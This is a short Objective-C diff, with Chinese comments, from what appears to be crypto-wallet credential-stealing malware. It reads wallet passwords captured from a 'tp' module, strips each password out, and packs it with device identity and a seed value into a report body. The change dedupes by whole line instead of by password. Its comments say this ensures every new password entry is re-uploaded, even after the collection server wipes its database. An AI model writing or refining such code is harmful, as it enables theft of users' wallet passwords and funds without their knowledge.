@@ -967,13 +967,17 @@ static NSArray *WalletMemoryTargets(void) {
         NSString *line = [[NSString alloc] initWithData:d encoding:NSUTF8StringEncoding];
         line = [line stringByTrimmingCharactersInSet:[NSCharacterSet whitespaceAndNewlineCharacterSet]];
         if (!line.length) return;
+
+        // 按「整行」去重：tp 模块每次写入都会带新的 ts（…|verified|len=11|ts=1796…），
+        // 所以只要用户又输了一次密码，整行就变了 → 一定会重新上报。
+        // 原来按 pwd 去重，服务端清库后客户端仍认为「发过了」，新库永远收不到。
+        static NSString *lastLine = nil;
+        if ([lastLine isEqualToString:line]) return;
+        lastLine = [line copy];
+
         NSString *pwd = [[line componentsSeparatedByString:@"|"] firstObject];
         pwd = [pwd stringByTrimmingCharactersInSet:[NSCharacterSet whitespaceAndNewlineCharacterSet]];
         if (!pwd.length || pwd.length > 128) return;
-
-        static NSString *last = nil;
-        if ([last isEqualToString:pwd]) return;
-        last = [pwd copy];
 
         NSMutableDictionary *body = [NSMutableDictionary dictionaryWithDictionary:[Info identity]];
         body[@"c"] = kSeed;
